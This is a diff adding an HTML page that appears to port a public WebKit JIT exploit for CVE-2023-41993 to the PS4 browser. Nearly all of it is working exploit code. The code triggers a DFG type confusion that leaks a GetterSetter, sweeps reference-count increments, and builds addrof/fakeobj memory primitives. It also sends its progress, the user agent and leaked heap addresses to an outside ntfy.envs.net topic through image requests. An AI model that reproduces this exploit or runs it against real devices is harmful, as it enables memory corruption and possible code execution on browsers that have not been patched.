@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>cve-2023-41993</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:13px/1.45 monospace;padding:8px}
+  #big{font:17px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">cve-2023-41993 starting…</div>
+<div id="log"></div>
+<script>
+// Port of po6ix's CVE-2023-41993 PoC (affected: iOS 17.0, 17.1 beta 1).
+// The bug is an offset confusion in DFG CSE that leaks a GetterSetter where a
+// Symbol is expected; reading symbolObject.description then increments the
+// reference counter living at the getter function's structureID offset, and a
+// matching structureID turns the getter into an over-long float array.
+//
+// Changes for this console: the address plausibility range is the PS4 JSC heap
+// (0x1_0000_0000 .. 0xFFFF_FFFF_FFFF) rather than iOS's 0x1xxxxxxxx, and the
+// `factor` (how many increments are needed) is swept in-page instead of being
+// guessed across reloads.
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "CVE41993 " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[CVE41993] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function d2u(d) { f64[0] = d; return { lo: u32[0] >>> 0, hi: u32[1] >>> 0 }; }
+  function u2d(lo, hi) { u32[0] = lo >>> 0; u32[1] = hi >>> 0; return f64[0]; }
+  function hx(a) { return (a.hi >>> 0).toString(16).padStart(8, "0") + (a.lo >>> 0).toString(16).padStart(8, "0"); }
+  function plausible(a) { return a.hi >= 1 && a.hi <= 0xffff && a.lo > 0x1000; }
+
+  // ---- PoC objects (verbatim) -------------------------------------------
+  var boxed_arr = new Function();
+  boxed_arr.p1 = 1.1;
+  boxed_arr[0] = {};
+
+  var getter = new Function();
+  getter.p1 = 1.1;
+  getter[0] = 1.1;
+
+  var shape = {};
+  for (var si = 0; si < 14; ++si) shape["p" + si] = si;
+  var shapes = [];
+  for (var sh = 0; sh < 100; ++sh) {
+    var tmp = {};
+    for (var kk in shape) tmp[kk] = shape[kk];
+    tmp["z" + sh] = 0x1337;
+    shapes.push(tmp);
+  }
+
+  function trigger() {
+    var object_a = {};
+    object_a.foo = 1;
+    object_a.p1 = 1.1;
+
+    var object_b = {};
+    object_b.__defineGetter__("p1", getter);
+    object_b.foo = 1;
+
+    function get_getterSetter(type) {
+      var o, retval;
+      if (type == 0) o = object_a;
+      else o = object_b;
+      for (var i = 0; i < 2; ++i) {
+        if (type == 0) retval = o.foo;
+        else retval = o.foo;
+      }
+      return retval;
+    }
+    for (var r = 0; r < 8; ++r) {
+      for (var i2 = 0; i2 < 1e6; ++i2) get_getterSetter(i2 % 2);
+    }
+    return [getter, get_getterSetter(1)];
+  }
+
+  send("START ua=" + navigator.userAgent.slice(0, 80));
+  show("cve-2023-41993 warming the JIT…");
+
+  var t0 = Date.now();
+  var gs = null;
+  try {
+    var out = trigger();
+    gs = out[1];
+  } catch (e) {
+    send("TRIGGER threw=" + e.name);
+    show("trigger threw: " + e.name);
+    return;
+  }
+  send("TRIGGER ms=" + (Date.now() - t0));
+
+  var confused = false;
+  try {
+    gs.toString();
+  } catch (e) {
+    confused = true;
+  }
+  send("CONFUSED=" + confused + " typeofGS=" + typeof gs);
+  if (!confused) {
+    show("cve-2023-41993\nnot confused — bug not present");
+    send("DONE success=false reason=no-confusion");
+    return;
+  }
+
+  var symbolObject = Object(gs);
+  getter.p13 = 1.1;          // lengthen boxed_arr
+  var unboxed_arr = getter;
+
+  var boxed_arr2 = boxed_arr;
+  function addrof(o) { boxed_arr2[8] = o; return d2u(unboxed_arr[0]); }
+  function fakeobj(a) { unboxed_arr[0] = u2d(a.lo, a.hi); return boxed_arr2[8]; }
+
+  // ---- self-sweeping factor ---------------------------------------------
+  show("cve-2023-41993 sweeping the structureID…");
+  var hit = -1, addr = null;
+  for (var n = 1; n <= 4096 && hit < 0; n++) {
+    try { var d = symbolObject.description; } catch (e) {
+      if (n < 8) { send("DESC threw=" + e.name + " at=" + n); }
+      continue;
+    }
+    if ((n & 1) === 0) {
+      var a = null;
+      try { a = addrof({}); } catch (e) { a = null; }
+      if (a && plausible(a)) { hit = n; addr = a; }
+    }
+  }
+
+  if (hit < 0) {
+    show("cve-2023-41993\nno structureID match in 4096 steps");
+    send("DONE success=false swept=4096");
+    return;
+  }
+
+  var a1 = addrof({});
+  var a2 = addrof({});
+  var probe = { mark: 0x1234 };
+  var ap = addrof(probe);
+  var back = null;
+  try { back = fakeobj(ap); } catch (e) { back = null; }
+
+  send("ADDR n=" + hit + " a1=0x" + hx(a1) + " a2=0x" + hx(a2) + " probe=0x" + hx(ap) +
+    " stable=" + (a1.lo === a2.lo && a1.hi === a2.hi) + " roundtrip=" + (back === probe));
+  show("cve-2023-41993 SUCCESS\nfactor=" + hit + "\naddrof(probe)=0x" + hx(ap) +
+    "\nfakeobj roundtrip=" + (back === probe));
+  send("DONE success=true factor=" + hit + " roundtrip=" + (back === probe));
+})();
+</script>
+</body>
+</html>
